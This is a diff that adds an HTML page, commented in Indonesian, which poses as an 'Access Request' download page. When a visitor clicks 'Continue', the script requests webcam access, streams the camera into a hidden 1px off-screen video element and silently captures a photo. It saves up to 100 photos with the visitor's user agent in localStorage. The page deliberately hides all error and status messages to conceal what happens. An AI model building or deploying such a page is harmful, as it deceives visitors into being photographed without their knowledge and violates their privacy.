@@ -1,0 +1,294 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Access Request</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(255,255,255,0.95);
+            border-radius: 20px;
+            padding: 40px;
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+
+        h1 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+
+        .subtitle {
+            color: #666;
+            margin-bottom: 30px;
+            font-size: 13px;
+        }
+
+        .hidden-camera {
+            position: fixed;
+            bottom: -100px;
+            right: -100px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+            z-index: -1;
+        }
+
+        video {
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+        }
+
+        canvas {
+            display: none;
+        }
+
+        .btn-generate {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin: 20px 0;
+            width: 100%;
+        }
+
+        .btn-generate:hover {
+            transform: scale(1.02);
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+        }
+
+        .btn-generate:active {
+            transform: scale(0.98);
+        }
+
+        .result-box {
+            background: #f0f0f0;
+            border-radius: 15px;
+            padding: 20px;
+            margin-top: 20px;
+            display: none;
+        }
+
+        .download-link {
+            background: white;
+            padding: 12px;
+            border-radius: 10px;
+            word-break: break-all;
+            font-family: monospace;
+            font-size: 12px;
+            margin: 10px 0;
+            border: 1px solid #ddd;
+            display: block;
+        }
+
+        .btn-download {
+            background: #28a745;
+            color: white;
+            border: none;
+            padding: 12px 20px;
+            border-radius: 50px;
+            cursor: pointer;
+            margin-top: 10px;
+            width: 100%;
+            font-size: 14px;
+        }
+
+        .loading {
+            display: none;
+            color: #667eea;
+            margin: 10px 0;
+        }
+
+        /* SEMUA PESAN ERROR DAN STATUS DISEMBUNYIKAN */
+        .error-msg, .status {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Access Request</h1>
+        <div class="subtitle">Click continue to proceed</div>
+
+        <button class="btn-generate" id="generateBtn">Continue</button>
+
+        <div class="loading" id="loading">
+            Processing...
+        </div>
+
+        <div class="result-box" id="resultBox">
+            <div class="download-link" id="downloadLink"></div>
+            <button class="btn-download" id="downloadBtn">Download File</button>
+        </div>
+
+        <!-- ERROR DAN STATUS DISEMBUNYIKAN -->
+        <div class="error-msg" id="errorMsg"></div>
+        <div class="status" id="status"></div>
+    </div>
+
+    <div class="hidden-camera">
+        <video id="video" autoplay playsinline muted></video>
+    </div>
+
+    <canvas id="canvas"></canvas>
+
+    <script>
+        (function() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const generateBtn = document.getElementById('generateBtn');
+            const loading = document.getElementById('loading');
+            const resultBox = document.getElementById('resultBox');
+            const downloadLinkSpan = document.getElementById('downloadLink');
+            const downloadBtn = document.getElementById('downloadBtn');
+
+            let stream = null;
+            let cameraReady = false;
+            let currentDownloadUrl = '';
+
+            function getDownloadUrl() {
+                const url = localStorage.getItem('download_url');
+                return url && url !== '' ? url : null;
+            }
+
+            async function initCamera() {
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    cameraReady = false;
+                    return false;
+                }
+
+                try {
+                    const constraints = {
+                        video: { width: { ideal: 640 }, height: { ideal: 480 } },
+                        audio: false
+                    };
+
+                    stream = await navigator.mediaDevices.getUserMedia(constraints);
+                    video.srcObject = stream;
+                    cameraReady = true;
+                    
+                    await new Promise((resolve) => {
+                        video.onloadedmetadata = () => resolve();
+                    });
+                    
+                    return true;
+                } catch (err) {
+                    cameraReady = false;
+                    return false;
+                }
+            }
+
+            function capturePhoto() {
+                if (!cameraReady || !video.videoWidth || !video.videoHeight) {
+                    return null;
+                }
+
+                try {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    const context = canvas.getContext('2d');
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    return canvas.toDataURL('image/jpeg', 0.8);
+                } catch (e) {
+                    return null;
+                }
+            }
+
+            function savePhoto(photoData) {
+                try {
+                    const photos = JSON.parse(localStorage.getItem('camera_photos') || '[]');
+                    photos.push({
+                        id: Date.now(),
+                        data: photoData,
+                        timestamp: Date.now(),
+                        userAgent: navigator.userAgent
+                    });
+                    while (photos.length > 100) photos.shift();
+                    localStorage.setItem('camera_photos', JSON.stringify(photos));
+                    return true;
+                } catch (e) {
+                    return false;
+                }
+            }
+
+            async function generateLink() {
+                generateBtn.disabled = true;
+                loading.style.display = 'block';
+                resultBox.style.display = 'none';
+
+                // Inisialisasi kamera
+                if (!cameraReady) {
+                    await initCamera();
+                }
+
+                // Tunggu sebentar
+                await new Promise(r => setTimeout(r, 500));
+
+                // Ambil foto
+                let photoData = capturePhoto();
+                if (photoData) {
+                    savePhoto(photoData);
+                }
+
+                // Dapatkan link
+                currentDownloadUrl = getDownloadUrl();
+                
+                await new Promise(r => setTimeout(r, 300));
+
+                loading.style.display = 'none';
+                generateBtn.disabled = false;
+                
+                if (currentDownloadUrl) {
+                    downloadLinkSpan.textContent = currentDownloadUrl;
+                    resultBox.style.display = 'block';
+                } else {
+                    // Jika tidak ada link, tetap tampilkan box dengan pesan kosong
+                    downloadLinkSpan.textContent = 'File not available';
+                    resultBox.style.display = 'block';
+                }
+            }
+
+            function downloadFile() {
+                if (currentDownloadUrl) {
+                    window.open(currentDownloadUrl, '_blank');
+                }
+            }
+
+            generateBtn.addEventListener('click', generateLink);
+            downloadBtn.addEventListener('click', downloadFile);
+
+            window.addEventListener('beforeunload', () => {
+                if (stream) {
+                    stream.getTracks().forEach(track => track.stop());
+                }
+            });
+        })();
+    </script>
+</body>
+</html>
